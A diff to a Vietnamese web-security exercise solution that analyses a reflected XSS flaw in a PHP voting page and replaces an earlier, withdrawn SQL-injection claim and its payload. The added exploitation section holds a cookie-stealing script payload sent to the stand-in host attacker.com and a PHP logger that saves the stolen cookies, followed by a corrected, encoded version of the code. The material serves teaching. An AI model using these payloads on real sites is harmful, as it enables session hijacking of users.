@@ -129,55 +129,64 @@
 ## BÀI TẬP 03: BÌNH CHỌN PHIM (vote.php)
 
 ### 1. Mô tả hoạt động của ứng dụng (0.5đ)
-- **Client:** Người dùng nhập `name` rồi gửi: `GET /vote.php?name=<tên>&action=vote HTTP/1.1`.
+- **Client:**
+  - Nếu chưa có tên, hiển thị form yêu cầu nhập: ô `name` và nút `Continue` gửi phương thức GET.
+  - Người dùng nhập tên và gửi: `GET /vote.php?name=<giá_trị>&action=vote HTTP/1.1`.
 - **Server:**
-  - Nhận `$_GET["name"]`. Lấy danh sách phim từ CSDL (`SELECT * FROM movies`).
-  - In liên kết bình chọn: `<a href=vote.php?movie=<?php echo $row["id"]; ?>&name=<?php echo $name;?>&action=vote>Vote</a>`.
-  - Khi click Vote $\to$ gửi GET request tới `vote.php` với tham số `movie` (id phim) và `name` để ghi nhận lượt bình chọn.
+  - Nhận tham số qua biến `$_GET["name"]`.
+  - Thực thi câu lệnh truy vấn tĩnh từ CSDL: `$sql = "SELECT * FROM movies";` để lấy danh sách phim hiển thị ra bảng.
+  - Tạo liên kết bình chọn dạng thẻ `<a>` tương ứng với từng phim:  
+    `<a href=vote.php?movie=<?php echo $row["id"]; ?>&name=<?php echo $name;?>&action=vote>Vote</a>`
 
 ### 2. Phân tích mã nguồn và xác định lỗ hổng (0.5đ)
-- **Phân tích các dòng mã nguồn lỗi:**
-  - **Dòng in liên kết Vote:**
+- **Phân tích các dòng mã nguồn trong đề bài:**
+  - **Dòng nhận dữ liệu `name`:**
+    ```php
+    $name = $_GET["name"];
+    ```
+    Máy chủ lấy trực tiếp dữ liệu từ URL mà **không lọc hay kiểm tra dữ liệu đầu vào**.
+  - **Dòng in liên kết bình chọn:**
     ```html
     <a href=vote.php?movie=<?php echo $row["id"]; ?>&name=<?php echo $name;?>&action=vote>Vote</a>
     ```
-    Thuộc tính `href` không có dấu ngoặc kép bao bọc và biến `$name` được in thẳng ra mà **không qua hàm lọc `htmlspecialchars()`**.
-  - **Đoạn code xử lý cập nhật vote:**
-    Câu lệnh cập nhật dạng:
-    ```php
-    $sql = "UPDATE movies SET votes = votes + 1 WHERE id = " . $_GET["movie"];
-    ```
-    Máy chủ nối trực tiếp tham số `movie` vào câu lệnh SQL mà **không kiểm tra hay ép kiểu số nguyên**.
-- $\Rightarrow$ **KẾT LUẬN LỖ HỔNG:** Từ các phân tích dòng mã lỗi trên, xác định ứng dụng dính 2 lỗ hổng: **Cross-Site Scripting (XSS)** trong thuộc tính thẻ HTML và **SQL Injection** tại tham số bình chọn `movie`.
+    Thuộc tính `href` không có dấu ngoặc kép bao bọc và biến `$name` được in thẳng trực tiếp vào liên kết mà **không qua hàm mã hóa thực thể HTML `htmlspecialchars()`**.
+  - **Đánh giá câu lệnh SQL:**  
+    Câu lệnh `$sql = "SELECT * FROM movies";` là câu truy vấn cố định (hardcoded), không hề ghép nối bất kỳ dữ liệu nào do người dùng nhập vào $\to$ **Hoàn toàn KHÔNG CÓ lỗ hổng SQL Injection**.
+- $\Rightarrow$ **KẾT LUẬN LỖ HỔNG:** Từ các phân tích trên, xác định ứng dụng dính lỗ hổng **Reflected Cross-Site Scripting (XSS) trong thuộc tính thẻ HTML (`href`)**. Kẻ tấn công có thể chèn các ký tự đặc biệt để bẻ gãy cấu trúc thẻ `<a>` và chèn mã JavaScript độc hại.
 
 ### 3. Kịch bản khai thác chi tiết (1.0đ)
-- **Giả sử trang web mục tiêu có địa chỉ là:** `http://abc.com/vote.php`  
+- **Giả sử trang web mục tiêu có địa chỉ là:** `http://abc.com/vote.php`
 - **Giả sử máy chủ của kẻ tấn công có địa chỉ là:** `http://attacker.com/get.php`
-- **Kịch bản 1: Khai thác XSS qua tham số `name` (Bẻ ngoặc thuộc tính href):**
-  - Nhìn mã nguồn thấy biến `$name` nằm trong `href=...` không có nháy kép. Kẻ tấn công thiết kế payload:  
-    `name = "><script>document.location='http://attacker.com/get.php?c='+document.cookie</script><a f="`
-  - Mã HTML sinh ra:
+- **Giai đoạn 1: Thiết kế Payload & Xác thực lỗ hổng (PoC):**
+  - Căn cứ mã nguồn: Thuộc tính `href` không có dấu nháy kép bọc ngoài (`href=vote.php...&name=$name...`), kẻ tấn công thiết kế payload dùng ký tự khoảng trắng hoặc dấu `>` để đóng thẻ `<a>` hiện tại và mở thẻ `<script>` mới:
+    - Nhập vào ô `name`: `"><script>alert('XSS_HREF')</script><a f="`
+  - URL request sinh ra:  
+    `http://abc.com/vote.php?name=%22%3E%3Cscript%3Ealert('XSS_HREF')%3C/script%3E%3Ca+f=%22&action=vote`
+  - Mã HTML sinh ra trên trình duyệt:
     ```html
-    <a href=vote.php?movie=1&name="><script>document.location='http://attacker.com/get.php?c='+document.cookie</script><a f="&action=vote>Vote</a>
+    <a href=vote.php?movie=1&name="><script>alert('XSS_HREF')</script><a f="&action=vote>Vote</a>
     ```
-  - Ký tự `>` đóng ngay thẻ `<a>` đầu tiên, thẻ `<script>` phía sau được trình duyệt thực thi $\to$ Đánh cắp cookie phiên.
-- **Kịch bản 2: Khai thác SQL Injection qua tham số `movie`:**
-  - Nhìn mã nguồn thấy `id = $movie` không có nháy bao bọc. Kẻ tấn công dùng kỹ thuật UNION-based:  
-    `vote.php?movie=-1 UNION SELECT 1,database(),user(),version(),5-- -&name=test&action=vote`
-  - Kết quả: Hiển thị tên CSDL và tài khoản người dùng quản trị ra màn hình.
+  - Ký tự `>` đóng ngay thẻ `<a>` đầu tiên lại; trình duyệt gặp thẻ `<script>` phía sau sẽ thực thi ngay lập tức và bật pop-up `XSS_HREF` $\to$ **Xác nhận lỗ hổng tồn tại**.
+- **Giai đoạn 2: Tấn công đánh cắp Cookie chiếm phiên (Session Hijacking):**
+  - Máy chủ attacker chuẩn bị file `get.php`:
+    ```php
+    <?php if(isset($_GET['c'])) file_put_contents('cookie.txt', $_GET['c']."\n", FILE_APPEND); ?>
+    ```
+  - Kẻ tấn công tạo URL độc hại gửi cho nạn nhân:  
+    `http://abc.com/vote.php?name="><script>document.location='http://attacker.com/get.php?c='%2Bdocument.cookie;</script><a f="&action=vote`
+  - Nạn nhân click link $\to$ Trình duyệt nạn nhân tự động thực thi script và gửi Cookie phiên về `attacker.com`. Kẻ tấn công mở file `cookie.txt` lấy cookie để mạo danh phiên đăng nhập của nạn nhân.
 
 ### 4. Đề xuất giải pháp và sửa mã nguồn an toàn (1.0đ)
-- **Sửa XSS:** Đặt thuộc tính trong nháy kép và dùng `htmlspecialchars()`:
+- **Nguyên tắc:** Dùng **Output Encoding** bọc giá trị thuộc tính trong cặp dấu nháy kép và dùng hàm `htmlspecialchars($data, ENT_QUOTES, 'UTF-8')`.
+- **Sửa mã nguồn tại dòng in liên kết Vote:**
   ```php
-  <a href="vote.php?movie=<?php echo (int)$row["id"]; ?>&name=<?php echo htmlspecialchars($name, ENT_QUOTES, 'UTF-8'); ?>&action=vote">Vote</a>
+  <td align="center">
+      <a href="vote.php?movie=<?php echo (int)$row['id']; ?>&name=<?php echo htmlspecialchars($name, ENT_QUOTES, 'UTF-8'); ?>&action=vote">Vote</a>
+  </td>
   ```
-- **Sửa SQL Injection:** Ép kiểu số nguyên và dùng Prepared Statements:
-  ```php
-  $movie_id = (int)$_GET["movie"];
-  $stmt = $link->prepare("UPDATE movies SET votes = votes + 1 WHERE id = ?");
-  $stmt->bind_param("i", $movie_id);
-  $stmt->execute();
-  ```
+- **Tác dụng:**
+  - Dấu nháy kép `href="..."` cố định giá trị thuộc tính.
+  - Hàm `htmlspecialchars(..., ENT_QUOTES)` chuyển đổi: `"` $\to$ `&quot;`, `>` $\to$ `&gt;`, `<` $	o$ `&lt;`. Kẻ tấn công không thể bẻ ngoặc để thoát khỏi thuộc tính `href`, mã script không bị thực thi.
 
 ---
 
